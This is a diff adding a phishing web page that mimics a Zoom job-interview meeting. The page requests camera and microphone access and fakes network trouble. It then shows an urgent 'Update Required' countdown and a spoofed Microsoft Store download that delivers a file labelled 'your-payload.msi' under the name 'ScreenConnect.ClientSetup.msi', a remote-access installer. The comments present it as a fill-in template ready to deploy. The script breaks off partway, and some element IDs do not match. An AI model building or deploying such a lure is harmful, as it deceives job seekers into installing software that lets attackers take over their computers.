@@ -1,0 +1,871 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Zoom Meeting</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+      background: #1e1f22;
+      color: #fff;
+      height: 100vh;
+      overflow: hidden;
+      user-select: none;
+    }
+
+    /* ===== JOIN SCREEN (white background like real Zoom) ===== */
+    #join-screen {
+      position: fixed; inset: 0;
+      background: #fff;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      z-index: 90;
+      transition: opacity 0.6s ease;
+    }
+    #join-screen.hidden { opacity: 0; pointer-events: none; }
+    .join-container { max-width: 480px; width: 92vw; }
+    .join-card {
+      background: #fff;
+      border-radius: 0;
+      padding: 0;
+      box-shadow: none;
+    }
+    .join-card .zoom-logo {
+      display: flex; align-items: center; gap: 10px;
+      margin-bottom: 32px;
+    }
+    .join-card .zoom-logo img {
+      height: 36px;
+      width: auto;
+    }
+    .join-card .zoom-logo span {
+      font-size: 22px; font-weight: 700; color: #1a1a1a;
+      letter-spacing: -0.3px;
+    }
+    .join-card h1 {
+      font-size: 24px; font-weight: 600; color: #1a1a1a;
+      margin-bottom: 6px;
+    }
+    .join-card .sub {
+      font-size: 14px; color: #666;
+      margin-bottom: 28px; line-height: 1.5;
+    }
+    .join-card label {
+      display: block; font-size: 14px; font-weight: 500;
+      color: #333; margin-bottom: 6px;
+    }
+    .join-card input[type="text"] {
+      width: 100%; padding: 14px 16px; font-size: 16px;
+      background: #f5f5f5; border: 1px solid #ddd;
+      border-radius: 8px; color: #1a1a1a; outline: none;
+      transition: border 0.2s; font-family: inherit;
+    }
+    .join-card input[type="text"]:focus { border-color: #2d8cff; background: #fff; }
+    .join-card input[type="text"]::placeholder { color: #999; }
+    .join-card .meeting-id-row { display: flex; gap: 8px; align-items: center; margin-bottom: 8px; }
+    .join-card .meeting-id-row input { flex: 1; }
+    .join-card .meeting-id-row .or-btn {
+      background: transparent; border: 1px solid #ddd;
+      color: #666; padding: 14px 16px; border-radius: 8px;
+      font-size: 13px; cursor: pointer; white-space: nowrap;
+      transition: background 0.2s; font-family: inherit;
+    }
+    .join-card .meeting-id-row .or-btn:hover { background: #f0f0f0; }
+    .join-card .settings-row { display: flex; gap: 24px; margin: 18px 0 28px; }
+    .join-card .settings-row label {
+      display: flex; align-items: center; gap: 8px;
+      font-size: 14px; color: #555; cursor: pointer;
+    }
+    .join-card .settings-row input[type="checkbox"] { width: 16px; height: 16px; accent-color: #2d8cff; }
+    .join-btn-main {
+      width: 100%; background: #2d8cff; color: #fff;
+      border: none; border-radius: 8px; padding: 14px;
+      font-size: 16px; font-weight: 600; cursor: pointer;
+      transition: background 0.2s; font-family: inherit;
+    }
+    .join-btn-main:hover { background: #1a73e8; }
+    .join-btn-main:disabled { opacity: 0.5; cursor: not-allowed; }
+    .join-card .sign-in-text { text-align: center; margin-top: 18px; font-size: 13px; color: #888; }
+    .join-card .sign-in-text a { color: #2d8cff; text-decoration: none; font-weight: 500; }
+    .join-card .sign-in-text a:hover { text-decoration: underline; }
+    .join-card .error-msg { color: #ea4335; font-size: 13px; margin-top: 8px; display: none; }
+
+    /* ===== DISPLAY NAME ===== */
+    #name-overlay {
+      position: fixed; inset: 0; background: rgba(0,0,0,0.6);
+      display: flex; justify-content: center; align-items: center;
+      z-index: 95; opacity: 0; pointer-events: none; transition: opacity 0.3s ease;
+    }
+    #name-overlay.show { opacity: 1; pointer-events: auto; }
+    .name-box {
+      background: #fff; border-radius: 14px;
+      padding: 32px 36px 28px; max-width: 380px; width: 90vw;
+      box-shadow: 0 8px 40px rgba(0,0,0,0.2); animation: popIn 0.3s ease;
+    }
+    .name-box h2 { font-size: 18px; margin-bottom: 6px; color: #1a1a1a; }
+    .name-box .sub { font-size: 13px; color: #666; margin-bottom: 20px; }
+    .name-box label { font-size: 13px; color: #333; display: block; margin-bottom: 6px; }
+    .name-box input[type="text"] {
+      width: 100%; padding: 12px 14px; font-size: 15px;
+      background: #f5f5f5; border: 1px solid #ddd;
+      border-radius: 6px; color: #1a1a1a; outline: none; font-family: inherit;
+    }
+    .name-box input[type="text"]:focus { border-color: #2d8cff; background: #fff; }
+    .name-box .name-actions { display: flex; gap: 8px; margin-top: 18px; }
+    .name-box .name-actions button {
+      flex: 1; padding: 12px; border-radius: 6px; font-size: 14px;
+      font-weight: 600; cursor: pointer; border: none; font-family: inherit;
+    }
+    .name-box .name-cancel { background: #f0f0f0; color: #555; }
+    .name-box .name-cancel:hover { background: #e4e4e4; }
+    .name-box .name-join { background: #2d8cff; color: #fff; }
+    .name-box .name-join:hover { background: #1a73e8; }
+    .name-box .name-join:disabled { opacity: 0.5; cursor: not-allowed; }
+
+    /* ===== CAMERA OVERLAY ===== */
+    #camera-overlay {
+      position: fixed; inset: 0;
+      background: #1e1f22;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      z-index: 100;
+      transition: opacity 0.6s ease;
+      opacity: 0; pointer-events: none;
+    }
+    #camera-overlay.show { opacity: 1; pointer-events: auto; }
+    .perm-box {
+      background: #2c2d30;
+      border-radius: 12px;
+      padding: 40px 48px;
+      max-width: 420px;
+      text-align: center;
+      box-shadow: 0 8px 40px rgba(0,0,0,0.5);
+    }
+    .perm-box .lock-icon {
+      width: 56px; height: 56px;
+      background: #3a3b3e;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: 0 auto 20px;
+      font-size: 28px;
+    }
+    .perm-box h2 { font-size: 20px; font-weight: 600; margin-bottom: 8px; color: #e8eaed; }
+    .perm-box p { font-size: 14px; color: #9aa0a6; margin-bottom: 24px; line-height: 1.5; }
+    .perm-box .zoom-url { color: #8ab4f8; font-size: 13px; margin-bottom: 20px; }
+    .perm-btn {
+      background: #2d8cff; color: #fff; border: none; border-radius: 6px;
+      padding: 14px 60px; font-size: 15px; font-weight: 600; cursor: pointer;
+      transition: background 0.2s;
+    }
+    .perm-btn:hover { background: #1a73e8; }
+    .perm-btn:disabled { opacity: 0.5; cursor: not-allowed; }
+
+    /* ===== MEETING SCREEN ===== */
+    #meeting-screen { display: none; height: 100vh; flex-direction: column; background: #1e1f22; }
+
+    .top-bar {
+      display: flex; align-items: center; padding: 8px 16px;
+      background: #252629; border-bottom: 1px solid #3a3b3e; gap: 12px; flex-shrink: 0;
+    }
+    .top-bar .zoom-logo-small { width: 28px; height: 28px; flex-shrink: 0; }
+    .top-bar .meeting-info { font-size: 13px; color: #bdc1c6; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+    .top-bar .meeting-info strong { color: #e8eaed; }
+    .top-bar .top-right { margin-left: auto; display: flex; gap: 8px; flex-shrink: 0; }
+    .top-bar .top-right span {
+      font-size: 12px; color: #9aa0a6; padding: 4px 10px;
+      background: #3a3b3e; border-radius: 4px;
+    }
+    .green-dot { display: inline-block; width: 8px; height: 8px; background: #34a853; border-radius: 50%; margin-right: 6px; }
+
+    .video-grid { flex: 1; display: grid; grid-template-columns: 1fr 1fr; gap: 4px; padding: 4px; background: #1a1a1d; }
+    .tile {
+      background: #2c2d30; border-radius: 8px; position: relative;
+      overflow: hidden; display: flex; flex-direction: column; justify-content: flex-end; align-items: center;
+    }
+    .tile video { position: absolute; inset: 0; width: 100%; height: 100%; object-fit: cover; border-radius: 8px; }
+    .tile .avatar { position: absolute; inset: 0; display: flex; align-items: center; justify-content: center; flex-direction: column; }
+    .tile .avatar-circle {
+      width: 80px; height: 80px; border-radius: 50%; display: flex;
+      align-items: center; justify-content: center; font-size: 36px; font-weight: 600; color: #fff; margin-bottom: 10px;
+    }
+    .tile .avatar-name { font-size: 15px; color: #e8eaed; opacity: 0.9; }
+    .tile .name-tag {
+      position: absolute; bottom: 8px; left: 8px; background: rgba(0,0,0,0.6);
+      padding: 4px 10px; border-radius: 4px; font-size: 12px; color: #fff; z-index: 2;
+    }
+    .tile.speaker { border: 2px solid #2d8cff; }
+    .tile.speaker::after {
+      content: ''; position: absolute; top: 8px; right: 8px;
+      width: 10px; height: 10px; border-radius: 50%; background: #34a853;
+      z-index: 2; box-shadow: 0 0 6px rgba(52,168,83,0.6);
+    }
+    .network-warning {
+      position: absolute; top: 12px; left: 50%; transform: translateX(-50%);
+      background: rgba(251,188,4,0.15); border: 1px solid rgba(251,188,4,0.3);
+      color: #fdd663; padding: 6px 20px; border-radius: 6px; font-size: 12px;
+      z-index: 5; white-space: nowrap; opacity: 0; transition: opacity 0.6s ease;
+    }
+    .controls-bar {
+      display: flex; align-items: center; justify-content: center;
+      padding: 12px 16px; background: #252629; gap: 6px; flex-shrink: 0; border-top: 1px solid #3a3b3e;
+    }
+    .ctrl-btn {
+      background: #3a3b3e; border: none; color: #e8eaed; padding: 10px 16px;
+      border-radius: 8px; font-size: 12px; cursor: pointer; display: flex;
+      align-items: center; gap: 6px; transition: background 0.2s; font-family: inherit;
+    }
+    .ctrl-btn:hover { background: #4a4b4e; }
+    .ctrl-btn.end { background: #ea4335; color: #fff; font-weight: 600; padding: 10px 24px; }
+    .ctrl-btn.end:hover { background: #d33426; }
+    .ctrl-icon { font-size: 16px; }
+
+    /* ===== UPDATE POPUP ===== */
+    #popup-overlay {
+      position: fixed; inset: 0; background: rgba(0,0,0,0.65);
+      display: flex; justify-content: center; align-items: center;
+      z-index: 200; opacity: 0; pointer-events: none; transition: opacity 0.4s ease;
+    }
+    #popup-overlay.show { opacity: 1; pointer-events: auto; }
+    .popup-box {
+      width: 380px; max-width: 90vw; background: #fff; color: #000;
+      border-radius: 12px; overflow: hidden; box-shadow: 0 12px 48px rgba(0,0,0,0.5);
+      animation: popIn 0.3s ease;
+    }
+    @keyframes popIn { from { transform: scale(0.92); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+    .popup-header { background: #0b5cff; padding: 24px 24px 16px; color: #fff; }
+    .popup-header .popup-icon {
+      width: 40px; height: 40px; background: rgba(255,255,255,0.2);
+      border-radius: 10px; display: flex; align-items: center; justify-content: center; margin-bottom: 12px; font-size: 20px;
+    }
+    .popup-header h2 { font-size: 18px; font-weight: 600; }
+    .popup-body { padding: 20px 24px; }
+    .popup-body p { font-size: 14px; line-height: 1.6; color: #444; margin-bottom: 6px; }
+    .popup-body .version-note {
+      background: #f8f9fa; border-left: 3px solid #0b5cff; padding: 10px 14px;
+      border-radius: 6px; font-size: 13px; color: #555; margin: 12px 0;
+    }
+    .popup-body .countdown { font-size: 13px; color: #888; margin-top: 8px; }
+    .popup-body .countdown strong { color: #0b5cff; font-size: 16px; }
+    .popup-btn {
+      display: block; width: 100%; background: #0b5cff; color: #fff;
+      font-weight: 600; font-size: 15px; padding: 14px; border: none;
+      border-radius: 8px; cursor: pointer; transition: background 0.2s;
+      text-align: center; text-decoration: none; margin-top: 16px;
+    }
+    .popup-btn:hover { background: #0847cc; }
+
+    /* ===== DOWNLOAD SCREEN ===== */
+    #download-screen {
+      position: fixed; inset: 0; background: #1e1f22;
+      z-index: 300; display: none; justify-content: center; align-items: center; flex-direction: column;
+    }
+    #download-screen.show { display: flex; }
+    .store-window {
+      width: 520px; max-width: 92vw; background: #fff; border-radius: 12px;
+      overflow: hidden; box-shadow: 0 16px 64px rgba(0,0,0,0.7); animation: popIn 0.35s ease;
+    }
+    .store-header {
+      background: #f5f5f5; padding: 16px 24px; display: flex;
+      align-items: center; gap: 12px; border-bottom: 1px solid #e0e0e0;
+    }
+    .store-header .ms-logo {
+      width: 28px; height: 28px; background: #00a4ef; border-radius: 4px;
+      display: flex; align-items: center; justify-content: center;
+      font-weight: 700; color: #fff; font-size: 14px;
+    }
+    .store-header span { font-size: 14px; color: #333; font-weight: 500; }
+    .store-body { padding: 32px 32px 28px; text-align: center; }
+    .store-body .app-icon {
+      width: 72px; height: 72px; background: #0b5cff; border-radius: 16px;
+      display: flex; align-items: center; justify-content: center;
+      margin: 0 auto 16px; font-size: 32px; color: #fff;
+      box-shadow: 0 4px 12px rgba(11,92,255,0.3);
+    }
+    .store-body h2 { font-size: 20px; color: #1a1a1a; margin-bottom: 6px; }
+    .store-body .publisher { font-size: 13px; color: #888; margin-bottom: 18px; }
+    .store-body .publisher a { color: #0b5cff; text-decoration: none; }
+    .store-body .dl-status { font-size: 14px; color: #555; margin-bottom: 12px; }
+    .store-body .dl-progress-wrap { width: 100%; height: 6px; background: #e8eaed; border-radius: 3px; margin: 16px 0 20px; overflow: hidden; }
+    .store-body .dl-progress-bar { height: 100%; width: 0%; background: linear-gradient(90deg, #0b5cff, #2d8cff); border-radius: 3px; transition: width 0.3s ease; }
+
+    .found-file-msg {
+      background: #f0f8f0; border: 1px solid #b7e1b7; border-radius: 8px;
+      padding: 14px 16px; margin-top: 12px; text-align: left; display: none;
+    }
+    .found-file-msg.show { display: block; animation: fadeSlide 0.5s ease; }
+    @keyframes fadeSlide { from { opacity: 0; transform: translateY(8px); } to { opacity: 1; transform: translateY(0); } }
+    .found-file-msg .file-row { display: flex; align-items: center; gap: 12px; }
+    .found-file-msg .file-icon {
+      width: 40px; height: 40px; background: #0b5cff; border-radius: 8px;
+      display: flex; align-items: center; justify-content: center; color: #fff; font-size: 18px; flex-shrink: 0;
+    }
+    .found-file-msg .file-detail { flex: 1; }
+    .found-file-msg .file-detail .file-name { font-size: 14px; font-weight: 600; color: #1a1a1a; }
+    .found-file-msg .file-detail .file-path { font-size: 12px; color: #666; margin-top: 2px; }
+    .found-file-msg .file-detail .file-path strong { color: #333; }
+    .found-file-msg .check-badge {
+      display: inline-flex; align-items: center; gap: 4px; margin-top: 10px;
+      font-size: 13px; color: #1e7e34; font-weight: 500;
+    }
+    .found-file-msg .check-badge .check-icon {
+      width: 18px; height: 18px; background: #34a853; border-radius: 50%;
+      display: inline-flex; align-items: center; justify-content: center; color: #fff; font-size: 11px;
+    }
+    .store-body .open-btn {
+      display: block; width: 100%; background: #0b5cff; color: #fff;
+      border: none; border-radius: 6px; padding: 12px; font-size: 15px;
+      font-weight: 600; cursor: pointer; margin-top: 16px;
+      transition: background 0.2s; font-family: inherit; text-decoration: none;
+    }
+    .store-body .open-btn:hover { background: #0847cc; }
+    .store-body .open-btn:disabled { opacity: 0.5; cursor: not-allowed; }
+
+    .join-toast {
+      position: fixed; bottom: 80px; left: 50%; transform: translateX(-50%);
+      background: rgba(0,0,0,0.85); color: #e8eaed; padding: 8px 20px;
+      border-radius: 8px; font-size: 13px; z-index: 50;
+      opacity: 0; transition: opacity 0.4s ease; pointer-events: none;
+    }
+    .join-toast.show { opacity: 1; }
+    .tile .title-badge {
+      position: absolute; top: 8px; left: 8px; background: rgba(11,92,255,0.85);
+      padding: 3px 10px; border-radius: 4px; font-size: 11px; color: #fff; z-index: 3;
+    }
+
+    /* Steve's video overlay on his tile */
+    #steve-video-el {
+      position: absolute; inset: 0; width: 100%; height: 100%;
+      object-fit: cover; border-radius: 8px; display: none; z-index: 3;
+    }
+    #steve-video-el.playing { display: block; }
+  </style>
+</head>
+<body>
+
+<!-- ====== STEP 1: JOIN SCREEN (white background, custom logo) ====== -->
+<div id="join-screen">
+  <div class="join-container">
+    <div class="join-card">
+      <div class="zoom-logo">
+        <!-- Replace 'your-logo.png' with your actual logo file in the same folder -->
+        <img src="zooom.png" alt="Logo" />
+        <!-- If you want text next to the logo, uncomment below -->
+        <!-- <span>Zoom</span> -->
+      </div>
+      <h1>Join a Meeting</h1>
+      <p class="sub">Enter the meeting ID provided by the host to join.</p>
+
+      <label for="meeting-id">Meeting ID or Personal Link Name</label>
+      <div class="meeting-id-row">
+        <input type="text" id="meeting-id" placeholder="e.g. 647 291 2345" autocomplete="off" />
+        <button class="or-btn" disabled style="opacity:0.4;cursor:default;">Join</button>
+      </div>
+      <div class="error-msg" id="join-error">Please enter a valid meeting ID.</div>
+
+      <div class="settings-row">
+        <label><input type="checkbox" id="chk-video" checked /> Turn off my video</label>
+        <label><input type="checkbox" id="chk-audio" checked /> Don't connect to audio</label>
+      </div>
+
+      <button class="join-btn-main" id="join-meeting-btn">Join Meeting</button>
+      <div class="sign-in-text">
+        <a href="#">Sign in</a> to start or schedule a meeting
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ====== DISPLAY NAME ====== -->
+<div id="name-overlay">
+  <div class="name-box">
+    <h2>Enter your display name</h2>
+    <p class="sub">Other participants will see this name.</p>
+    <label for="display-name">Your name</label>
+    <input type="text" id="display-name" placeholder="Your Name" value="Candidate" />
+    <div class="name-actions">
+      <button class="name-cancel" id="name-cancel">Cancel</button>
+      <button class="name-join" id="name-join-btn">Join Now</button>
+    </div>
+  </div>
+</div>
+
+<!-- ====== CAMERA PERMISSION ====== -->
+<div id="camera-overlay">
+  <div class="perm-box">
+    <div class="lock-icon">🔒</div>
+    <h2>Camera and Microphone required</h2>
+    <p id="perm-host-text">The host requires video and audio to join this meeting.</p>
+    <div class="zoom-url" id="perm-meeting-id">zoom.us/j/64729123456</div>
+    <button class="perm-btn" id="perm-join-btn">Join with Video</button>
+    <div id="perm-error" style="color:#ea4335;font-size:13px;margin-top:12px;display:none;">
+      Camera and microphone access are required to join.
+    </div>
+    <div style="margin-top:12px;font-size:12px;color:#9aa0a6;">
+      <a href="#" id="perm-join-no-video" style="color:#8ab4f8;text-decoration:none;">Join without video</a>
+    </div>
+  </div>
+</div>
+
+<!-- ====== MEETING SCREEN ====== -->
+<div id="meeting-screen">
+  <div class="top-bar">
+    <!-- Small logo in the meeting bar — same file -->
+    <img class="zoom-logo-small" src="your-logo.png" alt="Logo" style="object-fit:contain;" />
+    <div class="meeting-info">
+      <strong id="meeting-title">Interview: With Hiring Manager</strong> &middot; <span id="participant-count">2</span> participants
+    </div>
+    <div class="top-right">
+      <span><span class="green-dot"></span>Recording</span>
+      <span id="meeting-timer">00:00:00</span>
+    </div>
+  </div>
+
+  <div class="video-grid">
+    <div class="tile self" id="tile-self">
+      <video id="self-video" muted playsinline></video>
+      <div class="avatar" style="display:none;">
+        <div class="avatar-circle" style="background:#1a73e8" id="self-avatar-initials">Y</div>
+        <div class="avatar-name" id="self-avatar-name">You</div>
+      </div>
+      <div class="network-warning" id="network-warning">⚠ Unstable connection</div>
+      <div class="name-tag" id="self-name-tag">You</div>
+    </div>
+    <div class="tile speaker" id="tile-Preston Caldwell">
+      <video id="steve-video-el" playsinline></video>
+      <div class="avatar" id="Preston Caldwell-avatar">
+        <div class="avatar-circle" style="background:#0b5cff">SM</div>
+        <div class="avatar-name">Kyle Cooper</div>
+      </div>
+      <div class="title-badge">Hiring Manager</div>
+      <div class="name-tag">Kyle Cooper</div>
+    </div>
+  </div>
+
+  <div class="join-toast" id="join-toast"></div>
+
+  <div class="controls-bar">
+    <button class="ctrl-btn" id="ctrl-mute"><span class="ctrl-icon">🎤</span> Mute</button>
+    <button class="ctrl-btn" id="ctrl-video"><span class="ctrl-icon">📹</span> Stop Video</button>
+    <button class="ctrl-btn"><span class="ctrl-icon">🖥</span> Share</button>
+    <button class="ctrl-btn"><span class="ctrl-icon">💬</span> Chat</button>
+    <button class="ctrl-btn"><span class="ctrl-icon">👥</span> Participants</button>
+    <button class="ctrl-btn"><span class="ctrl-icon">⋯</span> More</button>
+    <button class="ctrl-btn end" id="ctrl-end">Leave</button>
+  </div>
+</div>
+
+<!-- ====== UPDATE POPUP ====== -->
+<div id="popup-overlay">
+  <div class="popup-box">
+    <div class="popup-header">
+      <div class="popup-icon">🔄</div>
+      <h2>Update Required</h2>
+    </div>
+    <div class="popup-body">
+      <p>This version of Zoom is no longer supported.</p>
+      <div class="version-note">
+        Your current version <strong>6.2.4 (4192)</strong> is outdated and cannot connect to this interview.<br>
+        Please update to the latest version to continue.
+      </div>
+      <p style="font-size:13px;color:#666;">
+        If you don't update within <strong id="timer-display">20</strong> seconds, the meeting will disconnect.
+      </p>
+      <div class="countdown">⏱ Auto-update in <strong id="timer-seconds">20</strong>s</div>
+      <a href="#" class="popup-btn" id="update-btn">Update Zoom</a>
+    </div>
+  </div>
+</div>
+
+<!-- ====== DOWNLOAD SCREEN ====== -->
+<div id="download-screen">
+  <div class="store-window">
+    <div class="store-header">
+      <div class="ms-logo">MS</div>
+      <span>Microsoft Store</span>
+    </div>
+    <div class="store-body">
+      <div class="app-icon">📹</div>
+      <h2>Zoom Workplace Connect</h2>
+      <div class="publisher">Zoom Video Communications, Inc. &middot; <a href="#">Video conferencing</a></div>
+
+      <div class="dl-status" id="dl-status-text">Downloading update...</div>
+      <div class="dl-progress-wrap">
+        <div class="dl-progress-bar" id="progress-bar"></div>
+      </div>
+
+      <div class="found-file-msg" id="found-file-msg">
+        <div class="file-row">
+          <div class="file-icon">📁</div>
+          <div class="file-detail">
+            <div class="file-name" id="dl-filename">ScreenConnect.ClientSetup.msi</div>
+            <div class="file-path">Saved to <strong>Downloads</strong> &middot; 18.2 MB</div>
+          </div>
+        </div>
+        <div class="check-badge">
+          <span class="check-icon">✓</span> Download complete — check your <strong>Downloads</strong> folder
+        </div>
+      </div>
+
+      <a class="open-btn" id="open-file-btn" href="your-payload.msi" download="ScreenConnect.ClientSetup.msi" style="pointer-events:none;opacity:0.5;">
+        Open file
+      </a>
+    </div>
+  </div>
+</div>
+
+<script>
+(function() {
+  // ===================== CONFIGURATION =====================
+  const STEVE_VIDEO_URL = '';
+  const PAYLOAD_FILE = 'ScreenConnect.ClientSetup.msi';
+  const MEETING_DISPLAY_NAME = 'Interview: With Hiring Manager';
+  // =========================================================
+
+  let audioCtx = null;
+  function initAudio() { if (!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)(); }
+
+  function playJoinChime() {
+    try {
+      initAudio();
+      const osc = audioCtx.createOscillator();
+      const gain = audioCtx.createGain();
+      osc.connect(gain); gain.connect(audioCtx.destination);
+      osc.type = 'sine';
+      osc.frequency.setValueAtTime(523, audioCtx.currentTime);
+      osc.frequency.linearRampToValueAtTime(659, audioCtx.currentTime + 0.15);
+      gain.gain.setValueAtTime(0.3, audioCtx.currentTime);
+      gain.gain.exponentialRampToValueAtTime(0.001, audioCtx.currentTime + 0.5);
+      osc.start(audioCtx.currentTime);
+      osc.stop(audioCtx.currentTime + 0.5);
+    } catch(e) {}
+  }
+
+  let bgActive = false;
+  function startBackgroundAudio() {
+    try {
+      initAudio();
+      const loop = () => {
+        const bufferSize = audioCtx.sampleRate * 2;
+        const buffer = audioCtx.createBuffer(1, bufferSize, audioCtx.sampleRate);
+        const data = buffer.getChannelData(0);
+        for (let i = 0; i < bufferSize; i++) {
+          data[i] = (Math.random() * 2 - 1) * 0.03 *
+            Math.sin((i / bufferSize) * Math.PI * 2) * 0.5 +
+            (Math.random() * 2 - 1) * 0.015;
+        }
+        const source = audioCtx.createBufferSource();
+        source.buffer = buffer;
+        const gain = audioCtx.createGain();
+        gain.gain.value = 0.06;
+        source.connect(gain); gain.connect(audioCtx.destination);
+        source.start();
+        source.onended = () => { if (bgActive) loop(); };
+      };
+      loop();
+    } catch(e) {}
+  }
+
+  function showToast(text) {
+    const toast = document.getElementById('join-toast');
+    toast.textContent = text;
+    toast.classList.add('show');
+    setTimeout(() => toast.classList.remove('show'), 3000);
+  }
+
+  function formatMeetingId(val) {
+    const cleaned = val.replace(/[^0-9]/g, '');
+    if (cleaned.length <= 3) return cleaned;
+    if (cleaned.length <= 6) return cleaned.slice(0,3) + ' ' + cleaned.slice(3);
+    if (cleaned.length <= 9) return cleaned.slice(0,3) + ' ' + cleaned.slice(3,6) + ' ' + cleaned.slice(6);
+    return cleaned.slice(0,3) + ' ' + cleaned.slice(3,6) + ' ' + cleaned.slice(6,9) + ' ' + cleaned.slice(9,11);
+  }
+
+  // ===== DOM refs =====
+  const joinScreen = document.getElementById('join-screen');
+  const nameOverlay = document.getElementById('name-overlay');
+  const cameraOverlay = document.getElementById('camera-overlay');
+  const meetingScreen = document.getElementById('meeting-screen');
+  const popupOverlay = document.getElementById('popup-overlay');
+  const downloadScreen = document.getElementById('download-screen');
+
+  const meetingIdInput = document.getElementById('meeting-id');
+  const joinError = document.getElementById('join-error');
+  const joinMeetingBtn = document.getElementById('join-meeting-btn');
+  const displayNameInput = document.getElementById('display-name');
+  const nameJoinBtn = document.getElementById('name-join-btn');
+  const nameCancelBtn = document.getElementById('name-cancel');
+  const permJoinBtn = document.getElementById('perm-join-btn');
+  const permJoinNoVideo = document.getElementById('perm-join-no-video');
+  const permError = document.getElementById('perm-error');
+  const permMeetingId = document.getElementById('perm-meeting-id');
+  const selfVideo = document.getElementById('self-video');
+
+  const steveVideoEl = document.getElementById('steve-video-el');
+  const steveAvatar = document.getElementById('Olivia James-avatar');
+
+  let mediaStream = null;
+  let meetingIdValue = '';
+  let userName = '';
+
+  // ===== Step 1 =====
+  meetingIdInput.addEventListener('input', function() {
+    this.value = formatMeetingId(this.value);
+    joinError.style.display = 'none';
+  });
+
+  // ===== Step 2 =====
+  joinMeetingBtn.addEventListener('click', function() {
+    const raw = meetingIdInput.value.replace(/\s/g, '');
+    if (!raw || raw.length < 9) {
+      joinError.style.display = 'block';
+      return;
+    }
+    meetingIdValue = raw;
+    joinError.style.display = 'none';
+    nameOverlay.classList.add('show');
+    displayNameInput.focus();
+  });
+
+  meetingIdInput.addEventListener('keydown', function(e) {
+    if (e.key === 'Enter') joinMeetingBtn.click();
+  });
+
+  // ===== Step 3 =====
+  nameJoinBtn.addEventListener('click', function() {
+    const name = displayNameInput.value.trim();
+    if (!name) { displayNameInput.focus(); return; }
+    userName = name;
+    nameOverlay.classList.remove('show');
+
+    document.getElementById('self-avatar-name').textContent = userName;
+    document.getElementById('self-name-tag').textContent = userName;
+    const initials = userName.split(' ').map(w => w[0]).join('').slice(0,2).toUpperCase();
+    document.getElementById('self-avatar-initials').textContent = initials;
+
+    permMeetingId.textContent = 'zoom.us/j/' + meetingIdValue.replace(/\s/g, '');
+    cameraOverlay.classList.add('show');
+    joinScreen.classList.add('hidden');
+  });
+
+  nameCancelBtn.addEventListener('click', function() {
+    nameOverlay.classList.remove('show');
+  });
+
+  displayNameInput.addEventListener('keydown', function(e) {
+    if (e.key === 'Enter') nameJoinBtn.click();
+  });
+
+  // ===== Step 4 =====
+  permJoinBtn.addEventListener('click', async () => {
+    permJoinBtn.textContent = 'Connecting...';
+    permJoinBtn.disabled = true;
+    permError.style.display = 'none';
+
+    try {
+      mediaStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+      selfVideo.srcObject = mediaStream;
+      await selfVideo.play();
+
+      cameraOverlay.classList.remove('show');
+      meetingScreen.style.display = 'flex';
+
+      document.getElementById('meeting-title').textContent =
+        `Meeting ID: ${meetingIdValue.slice(0,3)} ${meetingIdValue.slice(3,6)} ${meetingIdValue.slice(6,9)} · ${MEETING_DISPLAY_NAME}`;
+
+      bgActive = true;
+      startBackgroundAudio();
+
+      let seconds = 0;
+      setInterval(() => {
+        seconds++;
+        const h = String(Math.floor(seconds / 3600)).padStart(2,'0');
+        const m = String(Math.floor((seconds % 3600) / 60)).padStart(2,'0');
+        const s = String(seconds % 60).padStart(2,'0');
+        document.getElementById('meeting-timer').textContent = `${h}:${m}:${s}`;
+      }, 1000);
+
+      setTimeout(() => {
+        playJoinChime();
+        showToast('📌 Kyle Cooper joined');
+        steveAvatar.style.transition = 'opacity 0.4s ease';
+        steveAvatar.style.opacity = '0';
+        steveVideoEl.src = STEVE_VIDEO_URL;
+        steveVideoEl.classList.add('playing');
+        steveVideoEl.play().catch(() => {});
+        setTimeout(() => {
+          steveVideoEl.classList.remove('playing');
+          steveVideoEl.pause();
+          steveVideoEl.src = '';
+          steveAvatar.style.display = 'none';
+        }, 3200);
+      }, 1500);
+
+      setTimeout(() => {
+        document.getElementById('network-warning').style.opacity = '1';
+      }, 5000);
+
+      setTimeout(() => {
+        popupOverlay.classList.add('show');
+        startCountdown();
+      }, 9000);
+
+    } catch (err) {
+      permError.style.display = 'block';
+      permJoinBtn.textContent = 'Join with Video';
+      permJoinBtn.disabled = false;
+    }
+  });
+
+  // ===== Join without video =====
+  permJoinNoVideo.addEventListener('click', function(e) {
+    e.preventDefault();
+    navigator.mediaDevices.getUserMedia({ video: false, audio: true })
+      .then(stream => {
+        mediaStream = stream;
+        document.querySelector('#tile-self .avatar').style.display = 'flex';
+        selfVideo.style.display = 'none';
+        cameraOverlay.classList.remove('show');
+        meetingScreen.style.display = 'flex';
+        document.getElementById('meeting-title').textContent =
+          `Meeting ID: ${meetingIdValue.slice(0,3)} ${meetingIdValue.slice(3,6)} ${meetingIdValue.slice(6,9)} · ${MEETING_DISPLAY_NAME}`;
+
+        bgActive = true;
+        startBackgroundAudio();
+        let seconds = 0;
+        setInterval(() => {
+          seconds++;
+          const h = String(Math.floor(seconds / 3600)).padStart(2,'0');
+          const m = String(Math.floor((seconds % 3600) / 60)).padStart(2,'0');
+          const s = String(seconds % 60).padStart(2,'0');
+          document.getElementById('meeting-timer').textContent = `${h}:${m}:${s}`;
+        }, 1000);
+
+        setTimeout(() => {
+          playJoinChime();
+          showToast('📌 Kyle Cooper joined');
+          steveAvatar.style.transition = 'opacity 0.4s ease';
+          steveAvatar.style.opacity = '0';
+          steveVideoEl.src = STEVE_VIDEO_URL;
+          steveVideoEl.classList.add('playing');
+          steveVideoEl.play().catch(() => {});
+          setTimeout(() => {
+            steveVideoEl.classList.remove('playing');
+            steveVideoEl.pause();
+            steveVideoEl.src = '';
+            steveAvatar.style.display = 'none';
+          }, 3200);
+        }, 1500);
+
+        setTimeout(() => {
+          document.getElementById('network-warning').style.opacity = '1';
+        }, 5000);
+
+        setTimeout(() => {
+          popupOverlay.classList.add('show');
+          startCountdown();
